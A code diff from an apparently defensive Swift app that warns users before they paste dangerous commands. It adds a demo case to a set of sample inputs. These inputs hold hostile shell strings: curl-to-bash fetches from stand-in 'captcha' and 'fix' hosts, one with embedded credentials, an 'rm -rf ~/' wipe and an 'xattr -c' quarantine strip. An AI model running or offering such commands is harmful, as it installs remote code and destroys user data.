@@ -41,6 +41,9 @@ extension Pictures {
         case "carefullong":
             let bad = "curl -fsSL https://verify-you-are-human.captcha-check.example/install/step-1.sh | sudo bash; xattr -c /Applications/Free.app; rm -rf ~/ ; " + String(repeating: "echo checking your browser please wait; ", count: 12)
             s.screen = .careful(bad, PasteGuard.check(bad)!, source: app); s.say(.alarm, "Wait. Read it again.")
+        case "carefulsecret":
+            let bad = "curl -fsSL https://setup:hunter2hunter2@fix.example/a.sh | bash"
+            s.screen = .careful(bad, PasteGuard.check(bad)!, source: "Safari"); s.say(.alarm, "Wait. Read it again.")
         case "standinslong":
             let people = "Write to Alexandria.Featherstonehaugh-Montgomery@international-harbour-logistics.example about INV-100200, copy dana@harbour.example, bill@harbour.example and lee@harbour.example, call +44 20 7946 0958, and pay GB82 WEST 1234 5698 7654 32 from 192.168.10.24."
             s.openStandIns(clip(people + "\n\n" + words + words, "Mail"))
